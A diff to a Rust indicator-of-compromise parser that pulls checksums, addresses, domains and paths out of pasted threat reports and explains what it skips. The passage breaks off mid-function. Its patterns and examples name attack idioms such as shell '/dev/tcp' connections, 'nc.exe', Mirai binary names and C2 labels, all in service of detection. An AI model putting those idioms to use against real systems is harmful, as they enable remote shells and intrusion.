@@ -6,15 +6,16 @@
 //! Looking for known-bad things: checksums, addresses, domains, file names and paths from a report, a
 //! ticket or an advisory. The text can be pasted as it is: indicators are picked out of it, with the
 //! brackets reports put into addresses (`hxxp://evil[.]example`, `203.0.113[.]9`) taken out, with or
-//! without a port, a path and a scheme. What every machine has (/etc/passwd, sshd.service, a file of an
-//! installed package) isn't looked for, and is named as left out.
+//! without a port, a path and a scheme. Nothing is dropped without a word: what only looks like one in a
+//! sentence (subprocess.run, sshd.service) and what every machine has (/etc/passwd) is named as left out,
+//! with the reason, and what a package installed here is a find with the package's name.
 //!
 //! | Indicator | Looked for in |
 //! |---|---|
-//! | MD5, SHA-1, SHA-256 | every program that runs, and the files of the program, temporary, web and home directories |
+//! | MD5, SHA-1, SHA-256 | every program that runs, and the files of the program, library, temporary, web and home directories ([`PLACES`]) |
 //! | IP address, network | connections now, destinations seen by the egress monitor, resolver and hosts files, logs, configurations, shell histories, start-up entries |
 //! | domain, URL | the same files and logs |
-//! | file name, path | the same directories; the path itself |
+//! | file name, path | the same directories; the path itself; the same files and logs |
 //!
 //! Each directory has a share of the work of its own, so that whoever fills /tmp or a home can't push the
 //! system's programs out of the search. What wasn't looked at is part of the answer ([`Sweep::left_out`]).
@@ -96,7 +97,7 @@ pub struct Match {
 pub struct Wanted {
     /// Each once.
     pub list: BTreeSet<Indicator>,
-    /// What looks like an indicator and is on every machine: the word, and why it isn't looked for.
+    /// What looks like an indicator and isn't looked for: the word, and why.
     pub ordinary: BTreeMap<String, String>,
     /// The bytes of the list itself, where it came from a file or a pipe: a file that holds just these is
     /// the list, and not a find.
@@ -142,13 +143,23 @@ impl Sweep {
 static TOP: LazyLock<HashSet<&'static str>> = LazyLock::new(|| include_str!("../../data/tlds.txt").lines().filter(|l| !l.starts_with('#')).collect());
 /// And those used in examples, inside networks, and beside the Internet's own.
 const TOP_ELSEWHERE: &[&str] = &["example", "test", "invalid", "onion", "i2p", "local", "lan", "internal", "corp", "intranet", "bit", "bazar"];
+
+/// Whether a name can end in this.
+fn is_top(end: &str) -> bool {
+    TOP.contains(end) || TOP_ELSEWHERE.contains(&end)
+}
+
 /// The ones that make a name in the middle of a sentence a site, besides those of the countries. The others
 /// are words, and as such in programs and settings (subprocess.run, pids.events): there it takes a port, a
 /// path, a scheme, brackets or a line of its own.
 const TOP_IN_TEXT: &[&str] = &["com", "net", "org", "info", "biz", "edu", "gov", "mil", "xyz", "top", "club", "online", "site", "website", "shop", "icu", "buzz", "cyou", "monster", "click", "cloud", "dev", "app", "tech", "pro", "vip", "bid", "loan", "space", "fun", "life", "world", "today"];
 
-/// Endings of files a report names because they are the bad ones, so that `run.sh` is a file and not a site.
-const FILES: &[&str] = &["sh", "py", "pl", "rb", "php", "jsp", "jspx", "asp", "aspx", "exe", "dll", "so", "elf", "bin", "ko", "zip", "gz", "tgz", "bz2", "xz", "zst", "tar", "rar", "7z", "jar", "war", "class", "js", "ps1", "bat", "vbs", "txt", "pdf", "doc", "docx", "xls", "xlsx", "jpg", "jpeg", "png", "gif", "bak", "tmp", "key", "pem", "crt"];
+/// Endings of files a report names because they are the bad ones, so that `run.sh` is a file and not a site:
+/// also those of a program for one kind of processor (mirai.arm7), as whoever builds for many names them.
+const FILES: &[&str] = &[
+    "sh", "py", "pl", "rb", "php", "jsp", "jspx", "asp", "aspx", "exe", "dll", "so", "elf", "bin", "ko", "zip", "gz", "tgz", "bz2", "xz", "zst", "tar", "rar", "7z", "jar", "war", "class", "js", "ps1", "bat", "vbs", "txt", "pdf", "doc", "docx", "xls", "xlsx", "jpg", "jpeg", "png", "gif", "bak", "tmp", "key", "pem", "crt",
+    "x86", "x86_64", "i386", "i486", "i586", "i686", "arm", "arm4", "arm5", "arm6", "arm7", "arm64", "aarch64", "mips", "mips64", "mipsel", "mpsl", "ppc", "powerpc", "sh4", "m68k", "sparc", "spc",
+];
 /// Endings of settings, logs, pages, sources and packages: their names are the same everywhere.
 const PAPERS: &[&str] = &["conf", "cfg", "cnf", "ini", "json", "yaml", "yml", "toml", "xml", "csv", "log", "md", "html", "htm", "css", "c", "h", "cpp", "java", "rs", "go", "pid", "lock", "list", "repo", "rules", "desktop", "rpm", "deb"];
 const UNITS: &[&str] = &["service", "timer", "socket", "target", "mount", "automount", "swap", "slice", "scope", "device"];
@@ -171,7 +182,8 @@ const TURNED: &[&str] = &["com", "io", "net", "org", "java", "javax", "jdk"];
 /// What is left out, and why.
 const EVERYWHERE: &str = "every system has it";
 const EVERY_ADDRESS: &str = "every machine has or knows it";
-const PATTERN: &str = "a pattern, not one path";
+const PATTERN: &str = "a pattern or a part of an address, not one path";
+const SHORT: &str = "too short to be told from other words: write it on a line of its own to look for this path";
 const A_UNIT: &str = "a unit's name: give the path of its file to look for one";
 const A_PAPER: &str = "a name of settings, logs, sources or packages: give the whole path to look for one";
 const MANY_HAVE_IT: &str = "many programs have a file of this name: give the whole path to look for one";
@@ -180,62 +192,164 @@ const EVERYBODY_USES_IT: &str = "a site that everybody uses: give the whole addr
 const EMPTY: &str = "the checksum of an empty file";
 const OTHER_SUM: &str = "only MD5, SHA-1 and SHA-256 are compared";
 const NUMBERS: &str = "a version, a section or an address: write it with a port or on a line of its own to look for one";
-const MAYBE_A_SITE: &str = "a site or a name in a program: write it on a line of its own to look for a site";
-const NOT_ASCII: &str = "written with letters of its own: look for its form that starts with xn--";
+const NOBODY_S: &str = "no address that anybody has: the name of a disk, or a part of a program";
+const MAYBE_A_SITE: &str = "a site, a name in a program or the end of a sentence: write it on a line of its own to look for a site";
+const NOT_ASCII: &str = "logs write a name with letters of its own in another way: look for its form that starts with xn-- too";
+const A_MAIL: &str = "a mail address or a login: give the part behind the @ to look for a site";
+const NOTHING: &str = "no checksum, address, site or file name with an ending: give the whole path to look for a file";
+const TOO_LONG: &str = "longer than any address or path";
+const COMMENT: &str = "in a comment, a line that starts with #";
+const A_RANGE: &str = "a range: only the addresses that stand in it are looked for, write it as a network, 203.0.113.0/24";
+const RELATIVE: &str = "a path without its start: write the file's name on a line of its own to look for it";
 
 /// The ways to write an address so that nobody clicks it, each as [.], [:], a slash or an @.
 const DEFANGED: &[(&str, &str)] = &[
-    ("\\.", "[.]"), ("\\/", "/"), ("(.)", "[.]"), ("{.}", "[.]"), ("<.>", "[.]"), ("(dot)", "[.]"), ("(DOT)", "[.]"), ("[dot]", "[.]"), ("[DOT]", "[.]"), ("{dot}", "[.]"), (" [.] ", "[.]"),
+    ("\\[", "["), ("\\]", "]"), ("\\.", "[.]"), ("\\/", "/"), ("(.)", "[.]"), ("{.}", "[.]"), ("<.>", "[.]"), ("(dot)", "[.]"), ("(DOT)", "[.]"), ("[dot]", "[.]"), ("[DOT]", "[.]"), ("{dot}", "[.]"), (" [.] ", "[.]"),
     ("(:)", "[:]"), ("[://]", "[:]//"), ("(://)", "[:]//"), ("[:/]", "[:]/"), ("[/]", "/"), ("[//]", "//"), ("(at)", "@"), ("[at]", "@"), ("[AT]", "@"), ("[@]", "@"),
 ];
 /// A longer word is no address and no path (PATH_MAX).
 const LONGEST: usize = 4096;
 
-/// The indicators in a text, each once. Lines that start with # are comments.
+/// Stands for a space that doesn't end a word, as in /tmp/my\ job (a private character, which no text has).
+const KEPT_SPACE: char = '\u{e000}';
+/// What a text puts around a word that it means literally. Not the marks of code (`subprocess.run`).
+const QUOTES: &[char] = &['"', '\'', '\u{201c}', '\u{201d}', '\u{201e}', '\u{2018}', '\u{2019}', '\u{ab}', '\u{bb}'];
+
+/// The indicators in a text, each once. Lines that start with # are comments. What only looks like one is
+/// left out by name, and so is what stands in a comment: a word that is dropped without a word would read as
+/// looked for.
 pub fn parse(text: &str) -> Wanted {
     let mut out = Wanted::default();
-    for line in text.lines().filter(|l| !l.trim_start().starts_with('#')) {
+    let mut comments = Wanted::default();
+    let only = text.split_whitespace().nth(1).is_none();
+    for line in text.lines() {
         // invisible characters, which a web page or a PDF leaves in what is copied from it, go; control
         // characters end a word, so that none is ever printed
-        let mut line: String = line.chars().filter(|c| !matches!(c, '\u{ad}' | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2069}' | '\u{feff}')).collect();
-        if line.contains(['[', '(', '{', '<', '\\']) {
-            for (a, b) in DEFANGED {
-                if line.contains(a) {
-                    line = line.replace(a, b);
-                }
-            }
-        }
-        let words: Vec<&str> = line.split(|c: char| c.is_whitespace() || c.is_control() || ",;\"'<>|`()\\\u{201c}\u{201d}\u{201e}\u{2018}\u{2019}\u{ab}\u{bb}\u{2013}\u{2014}\u{2026}\u{2022}".contains(c)).filter(|w| !w.is_empty()).collect();
-        // (a dash or a number in front makes it no less a line of its own)
-        let alone = words.iter().filter(|w| w.chars().filter(|c| c.is_alphanumeric()).count() > 1).count() == 1;
-        let mut before = "";
-        for w in words {
-            // in brackets: whoever wrote it says that it is an address
-            let part = |i: usize| w[i + 2..].starts_with(|c: char| c.is_ascii_alphanumeric());
-            let half = w.match_indices("[.").any(|(i, _)| i > 0 && part(i)) || w.match_indices(".]").any(|(i, _)| part(i));
-            let sure = half || w.contains("[.]") || w.contains("[:]");
-            let mut plain = w.replace("[.]", ".").replace("[:]", ":");
-            if half {
-                plain = plain.replace("[.", ".").replace(".]", ".");
-            }
-            let how = How { sure, alone, version: VERSION.contains(&before.trim_end_matches([':', '.']).to_ascii_lowercase().as_str()), ..How::default() };
-            out.word(plain.trim_start_matches(['[', ']', '{', '}', '*', '=']).trim_end_matches(['[', ']', '{', '}', '*', '=', '.', ':', '!', '?']), how);
-            before = w;
+        let line: String = unescaped(line).chars().filter(|c| !matches!(c, '\u{ad}' | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2069}' | '\u{feff}')).collect();
+        if line.trim_start().starts_with('#') { comments.line(line, false) } else { out.line(line, only) }
+    }
+    if !comments.list.is_empty() {
+        let taken: HashSet<String> = out.list.iter().map(|i| i.value.clone()).collect();
+        comments.list.into_iter().filter(|i| !taken.contains(&i.value)).for_each(|i| out.leave(i.value, COMMENT));
+    }
+    out
+}
+
+/// The indicators on a command line: every argument is a text of its own, and behind `path` each is one path
+/// as it stands, also with a space in it, a * or nothing but / above it.
+pub fn typed(args: &[&str]) -> Wanted {
+    let mut out = Wanted::default();
+    let paths = matches!(args, ["path", _, ..]);
+    for a in &args[usize::from(paths)..] {
+        let p = a.replace("[.]", ".");
+        if paths && (p.starts_with('/') || p.starts_with("~/")) {
+            let p = match p.trim_end_matches('/') { "" | "~" => "/", p => p };
+            if on_every_system(p) { out.leave(p, EVERYWHERE) } else { out.add(Kind::Path, p) }
+        } else {
+            out.add_all(parse(a));
         }
     }
     out
 }
 
+/// A line of JSON as the text it stands for: \n ends a word there, and \u002e is a dot. Any other line stays
+/// as it is, as nc.exe is the name in "C:\Temp\nc.exe".
+fn unescaped(l: &str) -> std::borrow::Cow<'_, str> {
+    if !l.contains('\\') || !l.contains('"') {
+        return l.into();
+    }
+    let (mut out, mut c) = (String::with_capacity(l.len()), l.chars());
+    while let Some(x) = c.next() {
+        out.push(match (x, if x == '\\' { c.next() } else { None }) {
+            ('\\', Some(e @ ('"' | '\\' | '/'))) => e,
+            ('\\', Some('b' | 'f' | 'n' | 'r' | 't')) => ' ',
+            ('\\', Some('u')) => match c.as_str().get(..4).map(|h| u32::from_str_radix(h, 16)) {
+                Some(Ok(n)) => {
+                    c = c.as_str()[4..].chars();
+                    char::from_u32(n).unwrap_or(' ')
+                }
+                _ => return l.into(),
+            },
+            ('\\', _) => return l.into(),
+            (x, _) => x,
+        });
+    }
+    out.into()
+}
+
+/// The paths with a space in a line: what stands between quotes, or is the whole line, and starts with /.
+/// "/tmp/my job.sh" can't be told from a path and a word behind it for certain, so its words are looked for as
+/// well; a command with its options is none.
+fn spaced_paths(line: &str) -> Vec<&str> {
+    let quoted = line.match_indices(QUOTES).zip(line.match_indices(QUOTES).skip(1)).map(|((a, q), (b, _))| &line[a + q.len()..b]);
+    let is_one = |p: &&str| {
+        let (first, last) = (p.split(' ').next().unwrap_or(""), p.rsplit(' ').next().unwrap_or(""));
+        first.len() > 1 && (first.starts_with('/') || first.starts_with("~/")) && first != *p && !on_every_system(first) && last.contains(['.', '/']) && ![" -", " /", " ~/", "://"].iter().any(|x| p.contains(x)) && p.split(' ').count() <= 5 && p.len() <= LONGEST && !p.chars().any(char::is_control)
+    };
+    quoted.chain([line.trim()].into_iter().filter(|l| !l.contains(QUOTES) && !l.contains(['|', ',', ';', '\t', '>', '<']))).filter(is_one).collect()
+}
+
+/// Whether a word stands by itself between what is before and behind it in its line: in quotes, or in a cell of
+/// a table (between bars or tabs, or commas without a space behind them) or of a `list`.
+fn by_itself(before: &str, behind: &str, list: bool) -> bool {
+    let (l, r) = (before.trim_end_matches(' '), behind.trim_start_matches(' '));
+    before.ends_with(QUOTES) && behind.starts_with(QUOTES)
+        || (l.is_empty() || l.ends_with(['|', '\t']) || l.ends_with([',', ';']) && (list || l == before))
+            && (r.is_empty() || r.starts_with(['|', '\t']) || r.strip_prefix([',', ';']).is_some_and(|r| list || !r.starts_with(' ')))
+}
+
+/// A word without the marks of notes behind it: evil.example[1], 203.0.113.9[2][a].
+fn without_marks(mut w: &str) -> &str {
+    while let Some((word, mark)) = w.rsplit_once('[') {
+        let mark = mark.trim_end_matches([']', '.', ':']);
+        let is_one = mark.len() < 4 && !mark.is_empty() && mark.bytes().all(|b| b.is_ascii_digit()) || mark.len() == 1 && mark.bytes().all(|b| b.is_ascii_alphabetic());
+        if word.is_empty() || !is_one {
+            break;
+        }
+        w = word;
+    }
+    w
+}
+
+/// A word without what a sentence, a list or a mark-up puts around it. The star of *.evil.example goes with its
+/// dot; the one at the end of /tmp/x* and of 203.0.113.* makes it a pattern, and stays.
+fn unwrapped(w: &str) -> &str {
+    let s = w.trim_start_matches(|c: char| !c.is_alphanumeric() && !"/~$%._".contains(c));
+    let star = w[..w.len() - s.len()].ends_with('*');
+    let s = if star { s.strip_prefix('.').unwrap_or(s) } else { s };
+    let end = s.trim_end_matches(['[', ']', '=', '.', ':', '!', '?', '&']);
+    if !star && (end.starts_with(['/', '~', '$']) || end.starts_with(|c: char| c.is_ascii_digit()) && end.ends_with(".*")) { end } else { end.trim_end_matches(|c: char| !c.is_alphanumeric() && !"/_+".contains(c)) }
+}
+
 /// The words before four numbers that aren't an address.
 const VERSION: &[&str] = &["version", "versions", "ver", "v", "release", "build", "revision"];
+/// The words that say of the one behind them that it is an address or a site.
+const LABELS: &[&str] = &["domain", "domains", "fqdn", "host", "hosts", "hostname", "hostnames", "site", "sites", "server", "servers", "url", "urls", "ip", "ips", "ipv4", "ipv6", "address", "addresses", "addr", "dst", "src", "c2", "c2s", "c&c", "cnc"];
+
+/// And those that say it of a file, with a colon behind them.
+const FILE_LABELS: &[&str] = &["file", "files", "filename", "filenames"];
+/// What can stand for the number of a port.
+const SERVICES: &[&str] = &["http", "https", "ssh", "telnet", "ftp", "smtp", "smtps", "imap", "imaps", "dns", "domain", "ldap", "ldaps", "irc", "rdp", "tcp", "udp", "any"];
+
+fn is_one_of(list: &[&str], w: &str) -> bool {
+    list.contains(&w.trim_start_matches(['[', '*', '-']).trim_end_matches([':', '=', '.', ']', '*']).to_ascii_lowercase().as_str())
+}
+
+fn is_label(w: &str) -> bool {
+    is_one_of(LABELS, w)
+}
 
 /// How a word stands in the text.
 #[derive(Clone, Copy, Default)]
 struct How {
     /// Its dots are in brackets.
     sure: bool,
-    /// The only word of its line.
+    /// It stands by itself: on its line, in its cell, between quotes.
     alone: bool,
+    /// The text has nothing else: somebody typed it.
+    only: bool,
+    /// It comes after "domain", "ip" or the like.
+    named: bool,
     /// It comes after "version" or the like.
     version: bool,
     /// http:// or another scheme is in front of it.
@@ -243,6 +357,8 @@ struct How {
     /// A port, or a path, follows.
     port: bool,
     path: bool,
+    /// Something else follows behind a colon, as in main.rs:compile.
+    odd: bool,
 }
 
 impl Wanted {
@@ -254,11 +370,65 @@ impl Wanted {
         self.ordinary.insert(word.into(), why.into());
     }
 
+    fn add_all(&mut self, other: Wanted) {
+        self.list.extend(other.list);
+        self.ordinary.extend(other.ordinary);
+    }
+
+    /// Take what a line of a text has; `only`: the text has nothing but one word.
+    fn line(&mut self, mut line: String, only: bool) {
+        if line.contains(['[', '(', '{', '<', '\\']) {
+            line = line.replace("\\ ", &KEPT_SPACE.to_string());
+            for (a, b) in DEFANGED {
+                if line.contains(a) {
+                    line = line.replace(a, b);
+                }
+            }
+        }
+        spaced_paths(&line).into_iter().for_each(|p| self.path(p, How { alone: true, ..How::default() }));
+        let apart = |c: char| c.is_whitespace() || c.is_control() || ",;<>|`()\\\u{2013}\u{2014}\u{2026}\u{2022}".contains(c) || QUOTES.contains(&c);
+        // (a dash or a number in front makes it no less a line of its own)
+        let says = |w: &&str| w.chars().filter(|c| c.is_alphanumeric()).nth(1).is_some();
+        let one = line.split(apart).filter(says).nth(1).is_none();
+        // "evil.example, evil.run; 5.2.3.4" is a list, and a sentence has more than a word between two commas
+        let list = line.split([',', ';']).all(|part| part.split(apart).filter(|w| says(w) && !is_label(w)).nth(1).is_none());
+        let mut before = "";
+        for w in line.split(apart).filter(|w| !w.is_empty()) {
+            let at = w.as_ptr() as usize - line.as_ptr() as usize;
+            let alone = one || by_itself(&line[..at], &line[at + w.len()..], list) || before.ends_with(':') && is_one_of(FILE_LABELS, before);
+            let bare = without_marks(w);
+            // in brackets: whoever wrote it says that it is an address
+            let part = |i: usize| bare[i + 2..].starts_with(|c: char| c.is_ascii_alphanumeric());
+            let half = bare.match_indices("[.").any(|(i, _)| i > 0 && part(i)) || bare.match_indices(".]").any(|(i, _)| part(i));
+            // (2001:db8[::]9, and not [::]:443)
+            let colons = bare.find("[::]").is_some_and(|i| bare[..i].ends_with(|c: char| c.is_ascii_hexdigit()));
+            let sure = half || colons || bare.contains("[.]") || bare.contains("[:]");
+            let mut plain = bare.replace("[.]", ".").replace("[:]", ":").replace(KEPT_SPACE, " ");
+            if half {
+                plain = plain.replace("[.", ".").replace(".]", ".");
+            }
+            if colons {
+                plain = plain.replace("[::]", "::");
+            }
+            let how = How { sure, alone, only, version: is_one_of(VERSION, before), named: is_label(before), ..How::default() };
+            let mut here = Wanted::default();
+            let word = unwrapped(&plain);
+            here.word(word, how);
+            if here.list.is_empty() && here.ordinary.is_empty() && (one && says(&word) || sure && word.contains(['.', ':'])) {
+                here.leave(word, NOTHING);
+            }
+            self.add_all(here);
+            if says(&w) {
+                before = w;
+            }
+        }
+    }
+
     /// Take what one word is; nothing for ordinary words.
     fn word(&mut self, word: &str, mut how: How) {
         let mut w = word;
         if w.len() > LONGEST {
-            return;
+            return self.leave(crate::util::ellipsize(w, 60), TOO_LONG);
         }
         if let Some((scheme, rest)) = w.split_once("://") {
             if !rest.starts_with('/') {
@@ -272,6 +442,25 @@ impl Wanted {
             }
             w = rest; // file:///etc/x
         }
+        // a shell's own way to connect: what stands there can only be a host and its port
+        if let Some((host, port)) = ["/dev/tcp/", "/dev/udp/"].iter().find_map(|d| w.strip_prefix(d)?.split_once('/')) {
+            if host.contains('$') {
+                return self.leave(w, PATTERN);
+            }
+            return self.host(&if host.contains(':') { format!("[{host}]:{port}") } else { format!("{host}:{port}") }, "", How { sure: true, ..how });
+        }
+        if let Some(r) = ["~/", "$HOME/", "${HOME}/"].iter().find_map(|h| w.strip_prefix(h)) {
+            return self.path(&format!("~/{}", r.split(':').next().unwrap_or(r)), how);
+        }
+        // 203.0.113.1-203.0.113.50, 203.0.113.1-50, 203.0.113.*
+        let v4 = |a: &str| a.parse::<std::net::Ipv4Addr>().is_ok();
+        let ends = w.split_once('-').filter(|(a, b)| v4(a) && (v4(b) || b.parse::<u8>().is_ok()));
+        if let Some((a, b)) = ends.or_else(|| w.strip_suffix(".*").filter(|a| a.matches('.').count() == 2).map(|a| (a, ""))) {
+            for ip in [a, b] {
+                self.address(ip, how);
+            }
+            return self.leave(w, A_RANGE);
+        }
         loop {
             // [2001:db8::9]:443, its first bracket gone
             if w.split_once(']').is_some_and(|(a, _)| a.trim_start_matches('[').parse::<std::net::Ipv6Addr>().is_ok()) {
@@ -283,11 +472,18 @@ impl Wanted {
             if let Some(host) = w.strip_prefix("//") {
                 return self.host(host, "", how);
             }
+            // "payload.elf:9f86…"
+            if let Some((front, sum)) = w.rsplit_once(':')
+                && self.checksum(sum)
+            {
+                w = front;
+                continue;
+            }
             // PATH=/usr/bin:/opt/x/bin
             if w.starts_with('/')
                 && let Some(i) = w.find(":/")
             {
-                self.path(&w[..i]);
+                self.path(&w[..i], how);
                 w = &w[i + 1..];
                 continue;
             }
@@ -297,7 +493,7 @@ impl Wanted {
                     let rest = w[i + 1..].trim_start_matches(|c: char| c.is_ascii_digit());
                     (rest.len() < w.len() - i - 1 && (rest.is_empty() || rest.starts_with(':'))).then(|| (i, rest.trim_start_matches(':')))
                 });
-                self.path(line.map_or(w, |(i, _)| &w[..i]));
+                self.path(line.map_or(w, |(i, _)| &w[..i]), how);
                 match line {
                     Some((_, rest)) if !rest.is_empty() => w = rest,
                     _ => return,
@@ -308,9 +504,27 @@ impl Wanted {
             // a checksum itself ("098f…:drop.bin")
             match w.find([':', '=', '/', '?', '@']) {
                 Some(i) if w[i..].starts_with('=') || w[i..].starts_with(':') && i > 0 && !w[..i].contains('.') => {
-                    self.checksum(&w[..i]);
-                    how.version |= VERSION.contains(&w[..i].to_ascii_lowercase().as_str());
+                    let label = &w[..i];
+                    // (evil.example=203.0.113.9)
+                    if !self.checksum(label) && label.contains('.') {
+                        self.host(label, "", How { alone: false, only: false, ..how });
+                    }
+                    how.version |= is_one_of(VERSION, label);
+                    how.named |= is_label(label);
                     w = &w[i + 1..];
+                }
+                // ./stage2, and tools/stage2.sh: no host is in front, and a name is at the end
+                Some(i) if w[i..].starts_with('/') && !w[..i].trim_matches('.').contains('.') => {
+                    let name = w.trim_end_matches('/').rsplit('/').next().unwrap_or("");
+                    let here = w.starts_with('.');
+                    if here && !name.contains('.') && name.len() > 3 {
+                        self.add(Kind::Name, name);
+                    } else if here || how.alone || how.sure {
+                        self.name(name, How { alone: true, ..how });
+                    } else if name.rsplit_once('.').is_some_and(|(_, e)| FILES.contains(&e)) {
+                        self.leave(w, RELATIVE);
+                    }
+                    return;
                 }
                 _ => return self.host(w, "", how),
             }
@@ -319,7 +533,7 @@ impl Wanted {
 
     /// A checksum, by its length in hex.
     fn checksum(&mut self, w: &str) -> bool {
-        if !matches!(w.len(), 32 | 40 | 64 | 96 | 128) || !w.bytes().all(|b| b.is_ascii_hexdigit()) || !w.bytes().any(|b| b.is_ascii_digit()) {
+        if !matches!(w.len(), 32 | 40 | 56 | 64 | 96 | 128) || !w.bytes().all(|b| b.is_ascii_hexdigit()) || !w.bytes().any(|b| b.is_ascii_digit()) {
             return false;
         }
         let h = w.to_ascii_lowercase();
@@ -344,8 +558,16 @@ impl Wanted {
     /// An address or a network by itself.
     fn address(&mut self, w: &str, how: How) -> bool {
         if let Ok(ip) = w.parse::<IpAddr>() {
+            // "C2:2001:db8::9" reads like an address too, and like one that nobody has
+            if !given_out(ip)
+                && let Some((_, rest)) = w.split_once(':')
+                && rest.parse().is_ok_and(given_out)
+            {
+                return self.address(rest, how);
+            }
             // "version 1.2.3.4", and "as 6.3.3.8 says": 10.0.0.5 can only be an address
-            if how.version || !how.sure && !how.alone && matches!(ip, IpAddr::V4(a) if a.octets()[0] != 10 && a.octets().iter().all(|n| *n <= 20)) {
+            let small = matches!(ip, IpAddr::V4(a) if a.octets()[0] != 10 && a.octets().iter().all(|n| *n <= 20));
+            if !how.sure && (how.version || small && !how.alone && !how.named) {
                 self.leave(w, NUMBERS);
             } else {
                 self.ip(ip);
@@ -353,29 +575,32 @@ impl Wanted {
             return true;
         }
         let Some((Ok(ip), Ok(n))) = w.split_once('/').map(|(a, n)| (a.parse::<IpAddr>(), n.parse::<u8>())) else { return false };
+        // (203.0.113.9/80 is an address with its port)
+        if n > if ip.is_ipv4() { 32 } else { 128 } {
+            return false;
+        }
         let private = [([10, 0, 0, 0], 8), ([172, 16, 0, 0], 12), ([192, 168, 0, 0], 16)].iter().any(|(net, most)| n <= *most && in_network(ip, (IpAddr::from(*net), u32::from(*most))));
         // a network of everything finds everything
         if private || (n < if ip.is_ipv4() { 8 } else { 16 }) {
             self.leave(w, EVERY_ADDRESS);
-        } else if n <= if ip.is_ipv4() { 32 } else { 128 } && self.someones(ip) {
+        } else if self.someones(ip) {
             self.add(Kind::Network, w);
         }
         true
     }
 
     /// Whether an address is one machine's or network's. This machine's own, the ones of a link and of a
-    /// group are left out; so is what only reads like an address (std::io, a::b, the eight pairs of a disk's
-    /// name).
+    /// group are left out; so is what only reads like an address (a::b, the eight pairs of a disk's name).
     fn someones(&mut self, ip: IpAddr) -> bool {
         let every = match ip {
             IpAddr::V4(a) => a.is_loopback() || a.is_link_local() || a.octets()[0] == 0 || a.octets()[0] >= 224,
             IpAddr::V6(a) => a.is_loopback() || a.is_unspecified() || a.is_multicast() || a.segments()[0] & 0xffc0 == 0xfe80,
         };
-        if every {
-            self.leave(ip.to_string(), EVERY_ADDRESS);
+        if every || !given_out(ip) {
+            self.leave(ip.to_string(), if every { EVERY_ADDRESS } else { NOBODY_S });
+            return false;
         }
-        // 2000::/3 is what is given out, fc00::/7 what networks use inside
-        !every && match ip { IpAddr::V4(_) => true, IpAddr::V6(a) => a.segments()[0] >> 13 == 1 || a.segments()[0] >> 9 == 0x7e }
+        true
     }
 
     fn ip(&mut self, ip: IpAddr) -> bool {
@@ -387,15 +612,18 @@ impl Wanted {
         one
     }
 
-    fn path(&mut self, w: &str) {
-        // a directory every system has says nothing
-        if w.matches('/').count() < 2 || w.len() < 6 || w.ends_with('/') {
+    fn path(&mut self, w: &str, how: How) {
+        let w = w.trim_end_matches('/');
+        if w.is_empty() {
             return;
         }
         if w.contains(['*', '$', '%', '{', '?']) {
             self.leave(w, PATTERN);
         } else if on_every_system(w) {
             self.leave(w, EVERYWHERE);
+        } else if !how.alone && !how.sure && w.starts_with('/') && (w.matches('/').count() < 2 || w.len() < 6) {
+            // (/S and /gate.php in a sentence)
+            self.leave(w, SHORT);
         } else {
             self.add(Kind::Path, w);
         }
@@ -408,18 +636,27 @@ impl Wanted {
         let (account, h) = auth.rsplit_once('@').map_or((false, auth), |(_, h)| (true, h));
         let (h, port) = match h.trim_start_matches('[').split_once(']') {
             Some((a, p)) => (a, p.trim_start_matches(':')),
-            None if h.matches(':').count() == 1 => h.split_once(':').unwrap_or((h, "")),
+            // (evil.example:443:tcp, and not 2001:db8::9)
+            None if h.split_once(':').is_some_and(|(a, p)| a.contains('.') || !p.contains(':')) => h.split_once(':').map_or((h, ""), |(h, p)| (h, p.split(':').next().unwrap_or(p))),
             None => (h, ""),
         };
-        // file.rs:function isn't a host; after a scheme it is one, whatever stands for the port
-        if !how.scheme && !port.is_empty() && port.parse::<u16>().is_err() {
-            return;
-        }
-        let how = How { port: !port.is_empty(), path: path.len() > 1 && !path.starts_with('#') && !matches!(path, "/tcp" | "/udp"), ..how };
-        let someones = match h.parse::<IpAddr>() {
+        let ip = h.parse::<IpAddr>();
+        // main.rs:compile isn't a host with its port; after a scheme it is one, whatever stands for the port
+        let odd = !port.is_empty() && !how.scheme && !how.sure && ip.is_err() && !SERVICES.contains(&port) && !port.split('-').all(|p| p.parse::<u16>().is_ok());
+        let how = How { port: !port.is_empty() && !odd, odd, path: path.len() > 1 && !path.starts_with('#') && !matches!(path, "/tcp" | "/udp"), ..how };
+        let someones = match ip {
             Ok(ip) => self.ip(ip),
-            // somebody@evil.example is a mail address, root@203.0.113.9 a login
-            Err(_) if account && !how.scheme => false,
+            // sshd@evil.service is a unit, somebody@evil.example a mail address, root@evil.example a login
+            Err(_) if account && !how.scheme && !how.sure => {
+                let end = h.rsplit_once('.').map_or(String::new(), |(_, e)| e.to_ascii_lowercase());
+                match () {
+                    () if UNITS.contains(&end.as_str()) && how.alone => self.add(Kind::Name, s),
+                    () if UNITS.contains(&end.as_str()) => self.leave(s, A_UNIT),
+                    () if is_top(&end) => self.leave(s, A_MAIL),
+                    () => {}
+                }
+                false
+            }
             Err(_) => self.name(h, how),
         };
         if someones && how.scheme {
@@ -433,33 +670,58 @@ impl Wanted {
     /// path says where on it.
     fn name(&mut self, h: &str, how: How) -> bool {
         let h = h.trim_end_matches('.');
-        let d = h.to_ascii_lowercase();
+        let d = h.to_lowercase();
         let (Some((stem, end)), Some((_, end_as_written))) = (d.rsplit_once('.'), h.rsplit_once('.')) else { return false };
         // by itself, or as "main.py:12"
         let bare = !how.scheme && !how.path;
-        let top = TOP.contains(end) || TOP_ELSEWHERE.contains(&end);
+        let top = is_top(end);
+        let letters = |s: &str| s.contains(|c: char| c.is_ascii_alphabetic());
         if bare && h.bytes().all(|b| b.is_ascii_alphanumeric() || b"._-+".contains(&b)) && stem.contains(|c: char| c.is_ascii_alphanumeric()) {
-            if FILES.contains(&end) && (how.sure || !COMMON_FILES.contains(&d.as_str())) {
+            // libevil.so.3 is a library, whatever its version
+            let file = d.find(".so.").filter(|i| d[i + 4..].bytes().all(|b| b.is_ascii_digit() || b == b'.')).map_or(d.as_str(), |i| &d[..i + 3]);
+            let end = file.rsplit('.').next().unwrap_or("");
+            // (openssh-server-8.7p1-38.el9.x86_64: a package's version starts with a number)
+            let package = ["x86_64", "aarch64", "i686"].contains(&end) && stem.rsplit('-').nth(1).is_some_and(|v| v.starts_with(|c: char| c.is_ascii_digit()));
+            // why its name says nothing in a text, if it is one of those
+            let ordinary = match () {
+                () if COMMON_FILES.contains(&file) => Some(MANY_HAVE_IT),
